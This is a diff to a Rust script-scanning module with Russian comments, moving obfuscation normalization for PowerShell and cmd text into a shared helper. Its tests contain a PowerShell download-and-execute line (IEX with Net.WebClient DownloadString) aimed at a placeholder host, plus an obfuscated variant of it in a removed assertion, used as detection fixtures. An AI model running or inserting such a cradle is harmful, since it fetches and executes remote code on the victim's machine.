@@ -8,6 +8,7 @@
 //! `.ps1` в UTF-16 проходил мимо эвристик, здесь он декодируется.
 
 use crate::scan::RuleMatch;
+use smoky_core::command::glue;
 use smoky_core::rules::ScriptRules;
 use std::borrow::Cow;
 use std::cell::LazyCell;
@@ -75,48 +76,6 @@ pub fn decode(data: &[u8]) -> String {
     String::from_utf8_lossy(data).into_owned()
 }
 
-/// Нормализовать: нижний регистр, без `` ` `` и `^`, строки `'a'+'b'`,
-/// `"a"+"b"`, `"a" & "b"` склеены.
-pub fn normalize(text: &str) -> String {
-    let lower: String = text
-        .chars()
-        .filter(|&c| c != '`' && c != '^')
-        .flat_map(char::to_lowercase)
-        .collect();
-    let b = lower.as_bytes();
-    let mut out = String::with_capacity(lower.len());
-    let mut i = 0;
-    while i < b.len() {
-        let c = b[i];
-        if c == b'\'' || c == b'"' {
-            // Закрывающая кавычка, пробелы, + или &, пробелы, та же кавычка
-            let mut j = i + 1;
-            while j < b.len() && b[j] == b' ' {
-                j += 1;
-            }
-            if j < b.len() && (b[j] == b'+' || b[j] == b'&') {
-                let mut k = j + 1;
-                while k < b.len() && b[k] == b' ' {
-                    k += 1;
-                }
-                if k < b.len() && b[k] == c {
-                    i = k + 1;
-                    continue;
-                }
-            }
-        }
-        // Байты UTF-8 копируем как есть: границы символов не рвём, потому
-        // что пропускаем только ASCII
-        let start = i;
-        i += 1;
-        while i < b.len() && (b[i] & 0xc0) == 0x80 {
-            i += 1;
-        }
-        out.push_str(&lower[start..i]);
-    }
-    out
-}
-
 /// Текст только из ASCII: признаки ищут латиницу, а на остальных буквах
 /// границы слов (`\b`) в regex в десятки раз медленнее. Буква остаётся
 /// частью слова, пробел — пробелом.
@@ -144,7 +103,7 @@ fn text_indicators(
     rules: &ScriptRules,
     auto_run: Option<AutoRun<'_>>,
 ) -> Vec<(String, String, String, u32)> {
-    let text = latin(&normalize(source));
+    let text = latin(&glue(source));
     let mut found: Vec<(String, String, String, u32)> = rules
         .indicators
         .iter()
@@ -154,7 +113,7 @@ fn text_indicators(
     let ids: BTreeSet<String> = found.iter().map(|f| f.0.clone()).collect();
     // Разбор на процедуры нужен редко: только если сочетание вообще есть
     let auto_ids: LazyCell<Option<BTreeSet<&str>>, _> = LazyCell::new(|| {
-        let text = latin(&normalize(&auto_run?(source)));
+        let text = latin(&glue(&auto_run?(source)));
         Some(
             rules
                 .indicators
@@ -338,7 +297,7 @@ mod tests {
     }
 
     #[test]
-    fn decodes_utf16_and_normalizes() {
+    fn decodes_utf16() {
         let s = "IEX (New-Object Net.WebClient).DownloadString('http://x.test/a')";
         let mut le: Vec<u8> = s.encode_utf16().flat_map(|u| u.to_le_bytes()).collect();
         assert_eq!(decode(&le), s, "UTF-16 LE without BOM");
@@ -349,10 +308,6 @@ mod tests {
             .chain(s.encode_utf16().flat_map(|u| u.to_be_bytes()))
             .collect();
         assert_eq!(decode(&be), s);
-        assert_eq!(
-            normalize("I`E`X ('Down'+'loadStr' + 'ing') \"a\" & \"b\" ^p^i^n^g Привет"),
-            "iex ('downloadstring') \"ab\" ping привет"
-        );
         // Граница слова не сдвигается
         assert_eq!(latin("яiex iex — iex"), "_iex iex \u{1} iex");
     }
